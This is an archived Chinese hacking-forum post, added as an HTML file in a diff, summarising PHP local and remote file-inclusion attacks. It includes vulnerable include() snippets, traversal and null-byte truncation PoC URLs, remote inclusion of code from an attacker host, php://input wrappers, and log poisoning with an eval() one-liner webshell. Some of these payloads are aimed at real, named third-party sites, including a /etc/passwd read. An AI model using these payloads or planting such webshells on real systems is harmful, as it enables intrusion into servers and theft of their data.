@@ -1,0 +1,282 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>php包含那点事情</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>php包含那点事情</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2013-04-28 15:51:40
+
+<br>
+
+浏览：6315
+
+&nbsp;&nbsp;
+
+评论：21
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">php包含那点事情</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-04-28 15:51:40</span>
+<span class="meta_comments"><a href="articles-22603.html#comments">21</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">6315</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font color="Red">转个乌云上php include相关的总结帖，有很多内容也是从T00ls出去的。</font><br>
+<br>
+原地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F2196" target="_blank">http://zone.wooyun.org/content/2196</a><br>
+<br>
+有空就多整理下曾经研究过的知识和需要温顾的知识,明年可能去寻工作络. <br>
+<br>
+<br>
+关于PHP中LFI(Local File Include,本地文件包含)漏洞,大家都很熟悉了;paper很多很多,特别是国外的...不过 <br>
+<br>
+大家都懒得测试,我就来整理下. <br>
+<br>
+1.普通本地包含; <br>
+<br>
+&lt;?php <br>
+$query=$_GET['p']; <br>
+<br>
+include($query); <br>
+?&gt;<br>
+<br>
+<br>
+poc:<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8080/phpwite/include.php?p=../hanguo/test.php</a><br>
+<br>
+../hanguo/test.php为包含的路径. <br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/1412172242431f08cb1274291a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/1412172242431f08cb1274291a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+只要目标服务器支持上传，不管是jpg，txt，gif等都可以，在其中包含一句话木马即可，这种方法很简单没什么可说的。 <br>
+<br>
+2.截断本地包含 <br>
+require_once($a.'.php'); <br>
+<br>
+<br>
+include($a.".php"); <br>
+<br>
+等等类似此包含的函数..<br>
+<br>
+<br>
+在WINDOWS下还有特别用处: <br>
+<br>
+\.或者./或者\或者/截断 (WINDOWS都可以使用.) <br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-08824" target="_blank">波波虎 </a><br>
+<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.myhack58.com%2FArticle%2Fhtml%2F3%2F8%2F2011%2F31474.htm" target="_blank">截断的原理 </a><br>
+<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-02236" target="_blank">Linux包含截断例子</a> (Linux ./和/可以.) <br>
+<br>
+%00截断包含,有gpc=off和php版本限制 <br>
+<br>
+poc:<a href="https://www.t00ls.com/" target="_blank">http://127.0.0.1:8080/phpwite/include.php?p=../hanguo/test.php%00</a><br>
+<br>
+<br>
+3.远程包含 <br>
+<br>
+在allow_url_include=On就是远程文件包含了,为off那就只能本地包含了. <br>
+<br>
+测试case: <br>
+&lt;?php <br>
+$query=$_GET['p']; <br>
+<br>
+include($query.".php"); <br>
+?&gt;<br>
+<br>
+<br>
+连接:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.xsser.com%2Fexplame.php%3Fp%3Dhttp%3A%2F%2Fwww.axxer.com%2Fyeah.txt" target="_blank">http://www.xsser.com/explame.php?p=http://www.axxer.com/yeah.txt</a><br>
+<br>
+爆错了: <br>
+<br>
+Warning: main(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.axxer.com%2Fyeah.txt.php" target="_blank">http://www.axxer.com/yeah.txt.php</a>): failed to open stream: HTTP request failed! HTTP/1.1 404 Not Found in <br>
+<br>
+/var/www/htdocs/explame.php on line 3<br>
+<br>
+<br>
+include($query.".php");代码的缘故,在后面加上了".php",导致yeah.txt变成了yeah.txt.php. <br>
+<br>
+这里我们不需要截断啦,来个360计之----将计就计. <br>
+<br>
+在<a href="https://www.t00ls.com/" target="_blank">www.axxer.com创建个yeah.php</a>文件; <br>
+<br>
+然后<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.xsser.com%2Fexplame.php%3Fp%3Dhttp%3A%2F%2Fwww.axxer.com%2Fyeah" target="_blank">http://www.xsser.com/explame.php?p=http://www.axxer.com/yeah</a>,自动在后面加 <br>
+<br>
+上.php;多么爱。。。。 <br>
+<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.myhack58.com%2FArticle%2Fhtml%2F3%2F62%2F2006%2F13460.htm" target="_blank">远程包含小连接 </a><br>
+<br>
+我们还可以用php自带协议来利用: <br>
+<br>
+包含data:// 或者php://input 伪协议<br>
+<br>
+这个漏洞对于php5.0以下有效，5.3测试失败，其他大家自行总结。还是比较鸡肋，不过不亏为一种好思路。 <br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.schnelltest24.de%2Findex.php%3Fpage%3D%2Fetc%2Fpasswd%2F%2F" target="_blank">http://www.schnelltest24.de/index.php?page=/etc/passwd//</a>这个没有截断,我们尝试下用协议看看. <br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/141217224258a5257bef3466e6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/141217224258a5257bef3466e6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+利用协议然后POST发送利用代码,哈哈;多么有爱~~~~. <br>
+<br>
+4.日记包含高级利用 <br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-02236" target="_blank">Linux包含截断例子</a> <br>
+<br>
+此连接已经透露出技巧了呢,连接思路简单说下: <br>
+<br>
+(1)访问带有一句话的错误连接(<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ujn.edu.cn%2F%26amp%3Blt" target="_blank">http://www.ujn.edu.cn/&amp;lt</a>;%3fphp eval($_REQUEST[s ]);%3f&gt;xxxxxxxx...),此连接将记录到error.log错误记录文件中. <br>
+<br>
+<br>
+(2)找到包含漏洞的地方,包含到error.log文件的路径.然后在自定义s参数中输入我们恶意代码. (<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ujn.edu.cn%2Fenglish%2Fdepart.php%3Fs%3Dphpinfo" target="_blank">http://www.ujn.edu.cn/english/depart.php?s=phpinfo</a>();&amp;name=../../../../../../var/log/lighttpd/error.log/././..........) <br>
+<br>
+<br>
+一先限制以及突破: <br>
+类似<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exp.com%2Findex%26amp%3Blt" target="_blank">http://www.exp.com/index&amp;lt</a>;?php eval($_POST[cmd]);?&gt;.php <br>
+这样的提交，某些WEB服务器将会把空格做HTTP编码转成%20写入web日志,如果PHP包含&lt;?php%20eval($_POST[cmd]);?&gt;这样的语句肯定是不会成功的，所以我们必须把空格真正的写入WEB日志.<br>
+<br>
+可以使用:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fhuaidan.org%2Farchives%2F1144.html" target="_blank">伪造没有Connection HTTP标头的请求包</a> <br>
+<br>
+一点连接:<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.myhack58.com%2FArticle%2Fhtml%2F3%2F8%2F2011%2F31194.htm" target="_blank">内容1 </a><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.hackbase.com%2Ftech%2F2008-10-18%2F41959.html" target="_blank">内容2 </a><br>
+<br>
+<br>
+5.其他高级利用 <br>
+<br>
+(1)包含/proc/self/environ环境变量: <br>
+这个是利用Linux中的环境变量作为基础，很多时候这个方法行不通，因为没有/proc/self/environ的访问权限.同读取/etc/passwd一样<br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1412/1412172242089ff21ef0abaf67.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1412/1412172242089ff21ef0abaf67.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.myhack58.com%2FArticle%2Fhtml%2F3%2F62%2F2011%2F32008.htm" target="_blank">利用</a>(文章中第四点有详细介绍了.) <br>
+<br>
+(2) phpinfo临时文件爆破包含. //看情况而定,有的需要%00等特殊字符截断.上面介绍过了. <br>
+<br>
+(3)_SESSION爆破包含.&nbsp; &nbsp;//看情况而定,有的需要%00等特殊字符截断.上面介绍过了. <br>
+<br>
+<a href="https://pan.baidu.com/share/link?shareid=179572&amp;uk=3122795587&amp;third=0" target="_blank">(2) (3)点介绍 </a><br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.insomniasec.com%2Fpublications%2FLFI%2520With%2520PHPInfo%2520Assistance.pdf" target="_blank">phpinfo爆破包含pdf</a><br>
+<br>
+<br>
+<div class="quote"><blockquote>補充：PHP Version &gt;=5.3.4, &gt;=5.2.15 的 NULL byte poisoning已被fixed，加上gpc及各種過濾，基本上已死<br>
+RFI(远程包含)的後綴可以用?當成query string 來truncate<br>
+更多的Path Truncation: <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwebsec.wordpress.com%2F2009%2F11%2F28%2Ffreebsd-directory-listing-with-php-file-functions%2F" target="_blank">FreeBSD</a>、<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ush.it%2F2009%2F02%2F08%2Fphp-filesystem-attack-vectors%2F" target="_blank">Fuzz1</a>、<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.ush.it%2F2009%2F07%2F26%2Fphp-filesystem-attack-vectors-take-two%2F" target="_blank">Fuzz2</a>、<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.notsosecure.com%2Ffolder2%2F2010%2F02%2F02%2Flocal-file-inclusion-with-magic_quotes_gpc-enabled%2F" target="_blank">點號截斷</a>、<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.ptsecurity.com%2F2010%2F08%2Fanother-alternative-for-null-byte.html" target="_blank">Linux</a><br>
+PHP的伪协议又叫Wrapper：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fphp.net%2Fmanual%2Fen%2Fwrappers.php" target="_blank">http://php.net/manual/en/wrappers.php</a>，當中以php stream最為常用，例如在readfile而不是include等場景可以透過php://filter/read=convert.base64-encode/resource= 讀取base64後的文件；<br>
+又例如php://fd 的利用：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F230" target="_blank">http://zone.wooyun.org/content/230</a> (PHP Version &gt;=5.3.6 and &lt;= 5.4.3, 5.3.13)<br>
+要留意部分wrapper需要特定條件<br>
+<br>
+最後在Windows中包含临时文件可以嘗試大量上傳並遍曆tmp目錄，檔案名最长4个随机字符如php1A.tmp </blockquote></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
